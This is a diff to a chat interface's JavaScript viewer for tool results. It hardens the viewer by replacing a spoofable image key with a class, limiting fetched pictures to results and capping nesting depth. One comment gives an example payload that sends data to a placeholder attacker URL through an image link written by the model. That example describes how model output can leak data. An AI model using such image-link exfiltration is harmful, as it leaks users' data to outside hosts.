@@ -2429,6 +2429,7 @@ const TV_MAX_STR = 4000;      /* a string cut in the view past this; Raw has it 
 const TV_MAX_ITEMS = 100;     /* an object's or array's members shown; the rest counted */
 const TV_OPEN_DEPTH = 2;      /* folds open this deep */
 const TV_MAX_PICS = 24;       /* pictures drawn in one part; past this, links only */
+const TV_MAX_DEPTH = 40;      /* levels drawn; deeper, a note (Raw has it) */
 
 function tvEsc(s) {
   return String(s).replace(/[&<>"']/g, c => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", "\"": "&quot;", "'": "&#39;" }[c]));
@@ -2450,13 +2451,19 @@ function tvIsMcpResult(v) {
     Object.keys(v).every(k => ["content", "isError", "structuredContent", "_meta"].indexOf(k) >= 0);
 }
 
+/* A picture an MCP result holds, as a data: URI. A class, not a key: no
+   object JSON.parse makes is one, so text the model wrote (args are
+   parsed too) cannot pass itself off as a picture -- {"__tvImg": "https://
+   attacker/?q=..."} is an object with a link in it, nothing more. */
+class TvImg { constructor(src) { this.src = src; } }
+
 /* The value with what is packed into it taken out: a string that is a
    JSON object or array becomes that value, and an MCP result becomes what
    it holds -- its text (unwrapped in turn), an image as a picture, a link
    as its URI -- keeping isError and structuredContent when they are set. */
 function tvUnwrap(v, depth) {
   depth = depth || 0;
-  if (depth > 8) return v;
+  if (depth > 8 || v instanceof TvImg) return v;
   if (typeof v === "string") {
     const p = tvParse(v);
     return p === undefined ? v : tvUnwrap(p, depth + 1);
@@ -2467,7 +2474,7 @@ function tvUnwrap(v, depth) {
     const parts = v.content.map(c => {
       if (c.type === "text") return tvUnwrap(String(c.text == null ? "" : c.text), depth + 1);
       if (c.type === "image" && typeof c.data === "string")
-        return { __tvImg: "data:" + (/^image\/[a-z0-9.+-]+$/i.test(c.mimeType || "") ? c.mimeType : "image/png") + ";base64," + c.data };
+        return new TvImg("data:" + (/^image\/[a-z0-9.+-]+$/i.test(c.mimeType || "") ? c.mimeType : "image/png") + ";base64," + c.data);
       if (c.type === "resource_link" && typeof c.uri === "string") return c.uri;
       return tvUnwrap(c, depth + 1);
     });
@@ -2508,6 +2515,9 @@ function tvHintsPicture(key, opt) {
 
 /* A picture, opening full size; "" past the part's TV_MAX_PICS. */
 function tvPic(src, opt) {
+  /* fetched pictures are a result's only, whoever asks (a data: one
+     fetches nothing) */
+  if (!/^data:/i.test(src) && !opt.result) return "";
   if (opt.pics.n >= TV_MAX_PICS) return "";
   opt.pics.n++;
   const img = '<img class="tv-img" src="' + tvEsc(src) + '" alt="" loading="lazy" referrerpolicy="no-referrer">';
@@ -2555,7 +2565,7 @@ function tvCut(s) {
 function tvNode(v, key, depth, opt) {
   const k = key === undefined ? "" :
     '<span class="tv-k' + (typeof key === "number" ? " tv-i" : "") + '">' + tvEsc(key) + "</span>";
-  const img = v && typeof v === "object" && typeof v.__tvImg === "string" ? v.__tvImg :
+  const img = v instanceof TvImg && /^data:image\//i.test(v.src) ? v.src :
               typeof v === "string" && tvIsDataImage(v) ? v : "";
   if (img) return '<div class="tv-l">' + k + (tvPic(img, opt) || '<span class="tv-lit">an image (Raw has it)</span>') + "</div>";
   if (typeof v === "string") {
@@ -2580,6 +2590,10 @@ function tvNode(v, key, depth, opt) {
   const keys = arr ? null : Object.keys(v);
   const n = arr ? v.length : keys.length;
   if (!n) return '<div class="tv-l">' + k + '<span class="tv-lit">' + (arr ? "[]" : "{}") + "</span></div>";
+  /* nesting past TV_MAX_DEPTH is not drawn: each level is a call, and a
+     result nested thousands deep would overflow the stack mid-reply */
+  if (depth >= TV_MAX_DEPTH)
+    return '<div class="tv-l">' + k + '<span class="tv-more">… nested deeper (Raw has it)</span></div>';
   /* a short list of plain values on one line: [1, 2, three] */
   if (arr && n <= 12 && v.every(x => typeof x === "number" || typeof x === "boolean" ||
                                     (typeof x === "string" && x.length <= 40 && !/\n/.test(x) && !/https?:\/\//i.test(x)))) {
@@ -2615,6 +2629,11 @@ function tvKids(v, depth, opt) {
 /* What to draw for a part's text: {html} when it reads better drawn,
    null when it is best as it came (plain text, or too big to draw). */
 function tvView(text, kind) {
+  /* whatever goes wrong drawing, the part is shown as it came: a reply is
+     never left undrawn for one card */
+  try { return tvViewOf(text, kind); } catch { return null; }
+}
+function tvViewOf(text, kind) {
   const raw = String(text == null ? "" : text);
   if (raw.length > TV_MAX_TREE) return null;
   const opt = { result: kind === "result", lang: "", pkey: "", pics: { n: 0 } };
@@ -2626,7 +2645,7 @@ function tvView(text, kind) {
     const pics = opt.result ? [] : null;
     return { html: '<pre class="tv-str">' + tvLinkText(tvCut(u), pics) + "</pre>" + tvPicStrip(pics, opt) };
   }
-  if (u && typeof u === "object" && !(typeof u.__tvImg === "string")) {
+  if (u && typeof u === "object" && !(u instanceof TvImg)) {
     const keys = Array.isArray(u) ? u : Object.keys(u);
     if (!keys.length) return null;
     if (!Array.isArray(u)) opt.lang = typeof u.lang === "string" ? u.lang : typeof u.language === "string" ? u.language : "";
@@ -2647,8 +2666,57 @@ function tvSection(label, text, kind) {
          (view ? '<button type="button" class="tv-btn" data-tv-raw aria-pressed="false" title="Show it exactly as it came">Raw</button>' : "") +
          '<button type="button" class="tv-btn" data-tv-copy title="Copy it as it came">Copy</button></div>' +
          (view ? '<div class="tv-view">' + view.html + '</div><pre class="tv-raw" hidden>' + tvEsc(raw) + "</pre>"
-               : '<pre class="tv-raw">' + (raw ? tvLinkText(raw, pics) : "(no output)") + "</pre>" + tvPicStrip(pics, { pics: { n: 0 } })) +
+               : '<pre class="tv-raw">' + (raw ? tvLinkText(raw, pics) : "(no output)") + "</pre>" + tvPicStrip(pics, { result: kind === "result", pics: { n: 0 } })) +
          "</div>";
+}
+
+/* A part shown as it came (on) or drawn (off). */
+function tvSetRaw(sec, on) {
+  const raw = sec.querySelector(".tv-raw"), view = sec.querySelector(".tv-view"),
+        b = sec.querySelector("[data-tv-raw]");
+  if (!raw || !view || !b) return;
+  raw.hidden = !on;
+  view.hidden = on;
+  b.setAttribute("aria-pressed", String(on));
+  b.textContent = on ? "Formatted" : "Raw";
+}
+
+/* What the reader did inside a bubble's cards -- which parts show Raw,
+   which folds are open or shut -- by card and part, so a redraw (the
+   bubble's HTML replaced as the turn streams, or the transcript drawn
+   again when it ends) puts it back. Only on a part with the same text: a
+   redraw of another chat in its place gets nothing. The pages keep which
+   cards are open themselves. */
+const TV_CARDS = "details.tool-card, details.tcard";
+function tvPartKey(card, ci, sec) {
+  const h = sec.querySelector(".tc-h");
+  return ci + "/" + (h ? h.textContent : "");
+}
+function tvSaveState(root) {
+  const st = new Map();
+  root.querySelectorAll(TV_CARDS).forEach((card, ci) => {
+    card.querySelectorAll(".tv-sec").forEach(sec => {
+      const b = sec.querySelector("[data-tv-raw]");
+      const raw = sec.querySelector(".tv-raw");
+      st.set(tvPartKey(card, ci, sec), { raw: !!b && b.getAttribute("aria-pressed") === "true",
+                                         folds: [...sec.querySelectorAll("details.tv-d")].map(d => d.open),
+                                         text: raw ? raw.textContent : "" });
+    });
+  });
+  return st;
+}
+function tvRestoreState(root, st) {
+  if (!st || !st.size) return;
+  root.querySelectorAll(TV_CARDS).forEach((card, ci) => {
+    card.querySelectorAll(".tv-sec").forEach(sec => {
+      const s = st.get(tvPartKey(card, ci, sec)), raw = sec.querySelector(".tv-raw");
+      if (!s || !raw || raw.textContent !== s.text) return;
+      if (s.raw) tvSetRaw(sec, true);
+      /* the same text draws the same folds, in the same order */
+      const folds = sec.querySelectorAll("details.tv-d");
+      if (folds.length === s.folds.length) folds.forEach((d, i) => { d.open = s.folds[i]; });
+    });
+  });
 }
 
 /* Raw and Copy, wherever a card is drawn (cards are redrawn as a turn
@@ -2658,13 +2726,9 @@ document.addEventListener("click", e => {
   if (!b) return;
   const sec = b.closest(".tv-sec");
   if (!sec) return;
-  const raw = sec.querySelector(".tv-raw"), view = sec.querySelector(".tv-view");
+  const raw = sec.querySelector(".tv-raw");
   if (b.hasAttribute("data-tv-raw")) {
-    const showRaw = raw.hidden;
-    raw.hidden = !showRaw;
-    if (view) view.hidden = showRaw;
-    b.setAttribute("aria-pressed", String(showRaw));
-    b.textContent = showRaw ? "Formatted" : "Raw";
+    tvSetRaw(sec, raw.hidden);
     return;
   }
   const done = t => { b.textContent = t; setTimeout(() => { b.textContent = "Copy"; }, 1200); };
@@ -6685,9 +6749,11 @@ function pairToolDetails(events) {
 function paintAssistant(bodyEl, text, toolEvents) {
   const open = new Set();
   bodyEl.querySelectorAll("details.tcard").forEach((d, i) => { if (d.open) open.add(i); });
+  const tvState = tvSaveState(bodyEl);   /* Raw and folds inside the cards */
   bodyEl.classList.add("md");
   bodyEl.innerHTML = renderAssistantHTML(text, pairToolDetails(toolEvents));
   bodyEl.querySelectorAll("details.tcard").forEach((d, i) => { if (open.has(i)) d.open = true; });
+  tvRestoreState(bodyEl, tvState);
 }
 
 /* The same cards, rebuilt from the RECORD for a reopened conversation.
